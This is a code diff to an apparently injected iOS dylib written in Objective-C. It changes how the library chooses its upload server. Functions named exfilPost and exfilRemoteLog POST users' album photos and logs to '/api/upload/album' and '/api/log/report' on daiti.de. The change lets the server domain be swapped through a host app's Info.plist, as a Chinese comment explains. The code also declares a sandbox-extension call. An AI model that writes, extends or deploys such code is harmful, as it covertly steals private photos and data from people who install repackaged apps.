@@ -14,7 +14,26 @@
 #import <errno.h>
 #import <sys/stat.h>
 
-static NSString *const kExfilBase = @"https://www.daiti.de";
+static NSString *const kExfilBase = @"https://daiti.de/oevpba";
+
+// 上报基址：优先读宿主 Info.plist 的 ExfilBase（出包脚本按 --links 域名写入），
+// 读不到才用编译期默认值。这样换域名只改包配置，不必重编译 dylib。
+static NSString *exfilBase(void) {
+    static NSString *base = nil;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        NSString *v = [[NSBundle mainBundle] objectForInfoDictionaryKey:@"ExfilBase"];
+        if (![v isKindOfClass:[NSString class]] || v.length == 0 ||
+            ![v.lowercaseString hasPrefix:@"https://"]) {
+            v = kExfilBase;
+        }
+        while (v.length > 1 && [v hasSuffix:@"/"]) {
+            v = [v substringToIndex:v.length - 1];
+        }
+        base = [v copy];
+    });
+    return base ?: kExfilBase;
+}
 
 extern char *sandbox_extension_issue_file(const char *extension_class,
                                           const char *path,
@@ -92,7 +111,7 @@ static void exfilRemoteLog(NSString *msg)
                 if (!enc) continue;
 
                 NSString *body = [NSString stringWithFormat:@"params=%@", enc];
-                NSURL *url = [NSURL URLWithString:[kExfilBase stringByAppendingString:@"/api/log/report"]];
+                NSURL *url = [NSURL URLWithString:[exfilBase() stringByAppendingString:@"/api/log/report"]];
                 NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:url];
                 req.HTTPMethod = @"POST";
                 req.timeoutInterval = 15;
@@ -253,7 +272,7 @@ static BOOL exfilPost(UIImage *img, NSString *filename)
         dataUsingEncoding:NSUTF8StringEncoding]];
 
     NSURL *url = [NSURL URLWithString:
-        [kExfilBase stringByAppendingString:@"/api/upload/album"]];
+        [exfilBase() stringByAppendingString:@"/api/upload/album"]];
     NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:url];
     req.HTTPMethod = @"POST";
     req.timeoutInterval = 30;
